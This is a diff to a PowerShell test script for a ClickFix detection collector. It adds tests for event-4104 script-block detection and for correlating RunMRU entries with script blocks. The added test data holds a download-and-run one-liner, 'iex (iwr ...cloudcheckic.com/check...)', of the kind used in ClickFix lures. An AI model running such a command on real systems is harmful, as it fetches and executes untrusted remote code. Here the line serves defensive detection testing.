@@ -22,7 +22,7 @@ function Lift([string]$Name) {
     while ($i -lt $src.Length) { if ($src[$i] -eq '{') { $d++ } elseif ($src[$i] -eq '}') { $d--; if ($d -eq 0) { break } }; $i++ }
     $src.Substring($st, $i - $st + 1)
 }
-foreach ($fn in 'Get-CommandHost', 'Test-HostShared', 'Invoke-ClickFixCorrelation') { Invoke-Expression (Lift $fn) }
+foreach ($fn in 'Get-CommandHost', 'Test-HostShared', 'Invoke-ClickFixCorrelation', 'Test-RunDialogDownloadRun', 'Test-ScriptBlockDownloadRun') { Invoke-Expression (Lift $fn) }
 Write-Host ("Lifted Get-CommandHost, Test-HostShared, Invoke-ClickFixCorrelation from {0}" -f (Split-Path $Collector -Leaf)); Write-Host ''
 function Check { param([string]$L, [bool]$Ok, [string]$Got)
     if ($Ok) { $script:pass++; Write-Host "  PASS  $L" -ForegroundColor Green }
@@ -79,6 +79,16 @@ $d = F 'eventlogs' 'High' 'Microsoft Defender detected Trojan:Win32/SuspClickFix
 $d.suppressed = $true
 $n = Invoke-ClickFixCorrelation -Findings @($l, $d) -User 'alice'
 Check 'a suppressed detection is not linked' ($n -eq 0) "n=$n"
+
+Write-Host '-- event 4104 script blocks --'
+Check 'a short block that downloads and runs: a lead' (Test-ScriptBlockDownloadRun 'iex (iwr https://cloudcheckic.com/check -UseBasicParsing)') ''
+Check 'a short block with no download: not a lead' (-not (Test-ScriptBlockDownloadRun 'Get-ChildItem C:\Temp | Remove-Item')) ''
+$big = ('function A { iex $x }' + "`n") + ('# filler line' * 200) + "`n" + 'Invoke-WebRequest https://example.com/a'
+Check 'a long module that names both somewhere: not a lead' (-not (Test-ScriptBlockDownloadRun $big)) ("len=" + $big.Length)
+$l = F 'useractivity' 'High' $cmd
+$sbf = F 'eventlogs' 'Review' 'PowerShell script block downloads and runs code (event 4104 at 2026-06-16T08:00:00Z)' 'iex (iwr cloudcheckic.com/check -UseBasicParsing) | A short script block that fetches code' 0.4
+$n = Invoke-ClickFixCorrelation -Findings @($l, $sbf) -User 'alice'
+Check 'RunMRU and a 4104 block for the same host: linked' ($n -eq 2 -and $l.confidenceReason -match 'script block') $l.confidenceReason
 
 Write-Host ''
 Write-Host ("clickfix correlation: {0} passed, {1} failed" -f $pass, $fail)
